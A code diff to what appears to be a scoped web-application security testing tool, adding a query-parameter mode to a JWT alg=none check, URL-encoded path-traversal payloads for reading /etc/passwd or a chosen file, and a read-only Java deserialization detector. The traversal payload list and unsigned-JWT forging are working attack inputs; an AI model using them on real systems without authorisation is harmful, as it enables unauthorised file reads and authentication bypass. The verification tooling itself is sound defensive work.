@@ -29,6 +29,7 @@ Automation levels per playbook:
 
 from __future__ import annotations
 
+import base64
 import json
 import html
 from html.parser import HTMLParser
@@ -607,10 +608,24 @@ def _b64url(obj: dict) -> str:
 
 
 def check_jwt_alg_none(finding: dict, inputs: dict, project: Project) -> CheckResult:
-    """A-6: anonymous and invalid-signature controls before unsigned twins."""
+    """A-6: anonymous and invalid-signature controls before unsigned twins.
+
+    The token may travel in the Authorization header (default) or in a query
+    parameter (the shape WebGoat and several legacy APIs use). Both are
+    GET-only; no body/POST variant is offered because a state-changing auth
+    request would need a separate gate. AUTHN-critical: never live-run this
+    without the operator's per-check approval.
+    """
     token = (inputs.get('token') or '').strip()
     endpoint = (inputs.get('endpoint') or '/').strip() or '/'
+    location = (inputs.get('location') or 'header').strip().lower()
+    param = (inputs.get('param') or 'token').strip()
     host = finding['hostname']
+    if location not in ('header', 'query'):
+        return CheckResult('error','location must be header or query','',host,_now())
+    if (not param or len(param) > 80
+            or any(ch in param for ch in ('\r', '\n', '&', '=', ' '))):
+        return CheckResult('error','a bounded query parameter name is required','',host,_now())
     if not token or len(token) > 8192 or token.count('.') != 2 or '\r' in token or '\n' in token:
         return CheckResult('error','a bounded JWT (header.payload.signature) is required','',host,_now())
     header_b64,payload_b64,signature = token.split('.')
@@ -622,13 +637,26 @@ def check_jwt_alg_none(finding: dict, inputs: dict, project: Project) -> CheckRe
         return CheckResult('inconclusive',f'{host} unreachable','',host,_now())
     url = base + (endpoint if endpoint.startswith('/') else '/' + endpoint)
     exchanges: list[HTTPExchange] = []
-    observations=[]
+    observations=[f'location={location}' + (f' param={param}' if location == 'query' else '')]
+
+    def with_param(value: str) -> str:
+        parts = urllib.parse.urlsplit(url)
+        query = [(k, v) for k, v in urllib.parse.parse_qsl(parts.query,
+                                                           keep_blank_values=True)
+                 if k != param]
+        query.append((param, value))
+        return urllib.parse.urlunsplit((parts.scheme, parts.netloc, parts.path,
+                                        urllib.parse.urlencode(query), ""))
 
     def request(label,bearer=None):
         kwargs={'follow_redirects':False,'capture':exchanges}
+        target=url
         if bearer:
-            kwargs['headers']={'Authorization':f'Bearer {bearer}'}
-        code,_,body=_http('GET',url,**kwargs)
+            if location == 'header':
+                kwargs['headers']={'Authorization':f'Bearer {bearer}'}
+            else:
+                target=with_param(bearer)
+        code,_,body=_http('GET',target,**kwargs)
         body=body or ''
         observations.append(f'{label}={code} ({len(body)}b)')
         return code,body
@@ -4754,31 +4782,61 @@ def check_host_header_injection(finding: dict, inputs: dict,
                    evidence)
 
 
-_TRAVERSAL_PAYLOADS = ("../../../../etc/passwd",
+_TRAVERSAL_PAYLOADS = ("../../etc/passwd",
+                       "..%2f..%2fetc%2fpasswd",
+                       "%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+                       "../../../../etc/passwd",
                        "../../../../../../etc/passwd",
                        "../../../../../../../../etc/passwd",
                        "..%2f..%2f..%2f..%2fetc%2fpasswd",
                        "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+                       "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+                       "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
                        "....//....//....//....//etc/passwd",
                        "....//....//....//....//....//....//etc/passwd")
 _PASSWD_MARKER = "root:x:0:0"
+
+
+def _traversal_payloads(file_name: str) -> tuple[str, ...]:
+    """The fixed spellings, retargeted at the operator's file.
+
+    Encoded spellings are important: a filter that blocks a raw ``..`` or
+    ``/`` in the query string can still be bypassed when the decoder later
+    turns ``%2e%2e%2f`` into ``../``.  WebGoat 2025.3's
+    ``/PathTraversal/random-picture?id=`` is exactly that case (measured
+    2026-11-14).
+    """
+    encoded = urllib.parse.quote(file_name, safe="")
+    return tuple(p.replace("etc%2fpasswd", encoded).replace("etc/passwd", file_name)
+                 for p in _TRAVERSAL_PAYLOADS)
 
 
 def check_traversal_file_read(finding: dict, inputs: dict,
                               project: Project) -> CheckResult:
     """Proof-by-read for directory traversal / LFI.
 
-    One control (a filename that does not exist) then three traversal
-    spellings for `/etc/passwd`. Confirmation needs the file's own first line
-    in a 2xx response **and** the control clean; a gate, a failed control or a
-    transport error is `inconclusive`, never a negative. Only a read happens:
-    nothing is written, uploaded or executed.
+    One control (a filename that does not exist) then traversal spellings for
+    the requested file (default `/etc/passwd`). Confirmation needs the file's
+    own marker in a 2xx response **and** the control clean; a gate, a failed
+    control or a transport error is `inconclusive`, never a negative. Only a
+    read happens: nothing is written, uploaded or executed.
     """
     url = (inputs.get("url") or "").strip()
     param = (inputs.get("param") or "").strip()
+    file_name = (inputs.get("file") or "etc/passwd").strip().lstrip("/")
+    marker = (inputs.get("marker") or _PASSWD_MARKER).strip()
     if not url or not param:
         return CheckResult("error", "the URL and the file/path parameter are "
                            "required", "", finding.get("hostname") or "", _now())
+    if (not file_name or len(file_name) > 240
+            or any(ch in file_name for ch in ("\r", "\n", "\x00"))
+            or any(part == ".." for part in file_name.split("/"))):
+        return CheckResult("error", "the target file must be a bounded relative "
+                           "path without '..' segments", "",
+                           finding.get("hostname") or "", _now())
+    if not marker or len(marker) > 400 or "\r" in marker or "\n" in marker:
+        return CheckResult("error", "the expected marker must be one bounded line",
+                           "", finding.get("hostname") or "", _now())
     try:
         host = _checked_host(url, project, finding.get("hostname") or "")
     except (PermissionError, ValueError) as exc:
@@ -4794,8 +4852,13 @@ def check_traversal_file_read(finding: dict, inputs: dict,
                                                            keep_blank_values=True)
                  if k != param]
         query.append((param, value))
+        # Preserve already-encoded payload bytes (%2e%2f); urlencode's default
+        # would double-encode them and turn an encoded bypass into a literal
+        # "%2e" path segment (measured on WebGoat's random-picture filter).
         return urllib.parse.urlunsplit((parts.scheme, parts.netloc, parts.path,
-                                        urllib.parse.urlencode(query), ""))
+                                        urllib.parse.urlencode(
+                                            query, quote_via=urllib.parse.quote,
+                                            safe="%"), ""))
 
     control = f"udjat-control-{uuid.uuid4().hex[:10]}.txt"
     outcomes = []
@@ -4807,7 +4870,7 @@ def check_traversal_file_read(finding: dict, inputs: dict,
         return CheckResult("inconclusive", f"control request failed: {exc} — rerun",
                            "", host, _now())
     outcomes.append(f"control={ccode}")
-    if _PASSWD_MARKER in (cbody or ""):
+    if marker in (cbody or ""):
         return CheckResult(
             "inconclusive",
             "the control page already contains the marker; this response cannot "
@@ -4818,7 +4881,7 @@ def check_traversal_file_read(finding: dict, inputs: dict,
             "the control answered with a login/redirect/access gate; traversal "
             "cannot be judged from it", ";".join(outcomes), host, _now())
     hits = []
-    for payload in _TRAVERSAL_PAYLOADS:
+    for payload in _traversal_payloads(file_name):
         try:
             code, _hdrs, body = _http("GET", _with(payload),
                                       headers=request_headers,
@@ -4826,7 +4889,7 @@ def check_traversal_file_read(finding: dict, inputs: dict,
         except (OSError, ValueError, TimeoutError):
             outcomes.append(f"{payload}=transport-error")
             continue
-        found = _PASSWD_MARKER in (body or "")
+        found = marker in (body or "")
         outcomes.append(f"{payload}={code}/marker={found}")
         if 200 <= code < 300 and found:
             hits.append(payload)
@@ -4834,7 +4897,7 @@ def check_traversal_file_read(finding: dict, inputs: dict,
     if hits:
         return CheckResult(
             "confirmed",
-            f"the file parameter returned /etc/passwd content through "
+            f"the file parameter returned the requested file through "
             f"{len(hits)} traversal spelling(s); the control stayed clean",
             evidence, host, _now())
     if all("transport-error" in o for o in outcomes[1:]):
@@ -4844,6 +4907,112 @@ def check_traversal_file_read(finding: dict, inputs: dict,
     return CheckResult("not_found",
                        "no traversal spelling returned file content while the "
                        "control stayed clean", evidence, host, _now())
+
+
+_JAVA_SERIAL_B64_RE = re.compile(r"(?<![A-Za-z0-9+/])rO0AB[A-Za-z0-9+/=]{8,}")
+
+
+def check_java_deserialization_surface(finding: dict, inputs: dict,
+                                       project: Project) -> CheckResult:
+    """Read-only Java-native-deserialization surface detector.
+
+    It fetches one page and looks for a base64 Java stream header (``rO0AB`` /
+    ``AC ED 00 05``), a serialized-object content type, or the
+    ``ObjectInputStream`` + ``readObject`` source pair.  A marker is not proof
+    that the endpoint deserializes untrusted input, so this check is
+    deliberately fail-closed: it never submits an object and never returns
+    ``confirmed`` from a marker alone.
+    """
+    url = (inputs.get("url") or "").strip()
+    param = (inputs.get("param") or "token").strip()
+    if not url:
+        return CheckResult("error", "the page or endpoint URL is required", "",
+                           finding.get("hostname") or "", _now())
+    if (not param or len(param) > 80
+            or any(ch in param for ch in ("\r", "\n", "\x00"))):
+        return CheckResult("error", "a bounded parameter name is required", "",
+                           finding.get("hostname") or "", _now())
+    try:
+        host = _checked_host(url, project, finding.get("hostname") or "")
+    except (PermissionError, ValueError) as exc:
+        return CheckResult("error", f"scope refusal or bad URL: {exc}", "",
+                           finding.get("hostname") or "", _now())
+    bound = _bound_session_cookie(project, url)
+    headers = {"Cookie": bound} if bound else None
+    exchanges: list[HTTPExchange] = []
+    try:
+        code, hdrs, body = _http("GET", url, headers=headers,
+                                 follow_redirects=False, capture=exchanges)
+    except (OSError, ValueError, TimeoutError) as exc:
+        return CheckResult("inconclusive", f"request failed: {exc} — rerun", "",
+                           host, _now())
+    text = (body or "")[:200000]
+    from app.detection_probes import unavailable
+    if unavailable(code, hdrs, text):
+        return CheckResult("inconclusive",
+                           "the response is a login/redirect/access gate; no "
+                           "deserialization surface can be judged from it",
+                           f"status={code}", host, _now())
+    if code == 405:
+        return CheckResult("inconclusive",
+                           "GET was refused (405); provide a page URL that "
+                           "renders the form — no POST was sent",
+                           "status=405", host, _now())
+    if code >= 500:
+        return CheckResult("inconclusive",
+                           f"the page answered {code}; an unexplained error is "
+                           "not a deserialization surface",
+                           f"status={code}", host, _now())
+
+    content_type = ""
+    for key, value in (hdrs or {}).items():
+        if str(key).lower() == "content-type":
+            content_type = str(value).lower()
+            break
+    candidates = _JAVA_SERIAL_B64_RE.findall(text)
+    valid_streams = []
+    for candidate in candidates[:20]:
+        padded = candidate + "=" * ((4 - len(candidate) % 4) % 4)
+        try:
+            raw = base64.b64decode(padded, validate=False)
+        except (ValueError, TypeError):
+            continue
+        if raw.startswith(b"\xac\xed\x00\x05"):
+            valid_streams.append(candidate)
+    hex_marker = "aced0005" in text.lower().replace(" ", "").replace("-", "")
+    source_mention = ("objectinputstream" in text.lower()
+                      and "readobject" in text.lower())
+    param_present = bool(re.search(
+        rf'name\s*=\s*["\']{re.escape(param)}["\']', text, re.IGNORECASE))
+    serialized_content = "application/x-java-serialized-object" in content_type
+    evidence = (f"status={code}; bytes={len(text)}; b64_markers={len(candidates)}; "
+                f"valid_streams={len(valid_streams)}; hex_marker={hex_marker}; "
+                f"param={param}/present={param_present}; "
+                f"content_type={content_type or 'unknown'}; "
+                f"source_mention={source_mention}; object_submitted=no")
+    sample = exchanges[-1] if exchanges else None
+    if valid_streams or serialized_content or (candidates and param_present):
+        return CheckResult(
+            "inconclusive",
+            "Java serialization surface observed; no object was submitted, so "
+            "whether the endpoint deserializes untrusted input remains unverified",
+            evidence, host, _now(),
+            request_line=sample.request_line if sample else "",
+            response_excerpt=sample.response_excerpt if sample else "")
+    if candidates or hex_marker or source_mention:
+        return CheckResult(
+            "inconclusive",
+            "Java-serialization markers were present but did not prove a live "
+            "input surface; no object was submitted",
+            evidence, host, _now(),
+            request_line=sample.request_line if sample else "",
+            response_excerpt=sample.response_excerpt if sample else "")
+    return CheckResult(
+        "not_found",
+        "no Java-native serialization marker was found in this read-only page",
+        evidence, host, _now(),
+        request_line=sample.request_line if sample else "",
+        response_excerpt=sample.response_excerpt if sample else "")
 
 
 _DISCLOSURE_PATHS = {
@@ -6487,6 +6656,7 @@ CHECK_FUNCS: dict[str, Callable[[dict, dict, Project], CheckResult]] = {
     "second-order-injection-candidate": check_second_order_sink,
     "host-header-injection": check_host_header_injection,
     "traversal-file-read": check_traversal_file_read,
+    "java-deserialization-surface": check_java_deserialization_surface,
     "disclosure-endpoint": check_disclosure_endpoint,
     "reflected-marker": check_reflected_marker,
     "reflected-json-sink": check_reflected_json_marker,
@@ -6521,6 +6691,9 @@ INPUT_SPECS: dict[str, list[InputField]] = {
                    "crafts an alg=none twin and compares server responses."),
         InputField("endpoint", "Protected endpoint path", "text", False, "/",
                    "Path to test, e.g. /api/v1/users (default /)."),
+        InputField("location", "Token transport: header | query", "text", False, "header",
+                   "Use query for the WebGoat/legacy ?token= shape; both are GET-only."),
+        InputField("param", "Query parameter when location=query", "text", False, "token", ""),
     ],
     "otp-rate-limit-check": [
         InputField("url", "OTP-verification URL", "url", True, "",
@@ -6895,6 +7068,12 @@ INPUT_SPECS["sqlmap-injection-probe"] = [
 INPUT_SPECS["traversal-file-read"] = [
     InputField("url", "Endpoint URL that takes the file/path parameter", "url", True),
     InputField("param", "File/path parameter name", required=True),
+    InputField("file", "Target file relative to the traversal root", default="etc/passwd"),
+    InputField("marker", "Text that proves the file was read", default="root:x:0:0"),
+]
+INPUT_SPECS["java-deserialization-surface"] = [
+    InputField("url", "Page or endpoint to inspect (GET only)", "url", True),
+    InputField("param", "Serialized-object parameter/field name to look for", default="token"),
 ]
 INPUT_SPECS["reflected-marker"] = [
     InputField("url", "Endpoint URL", "url", True),
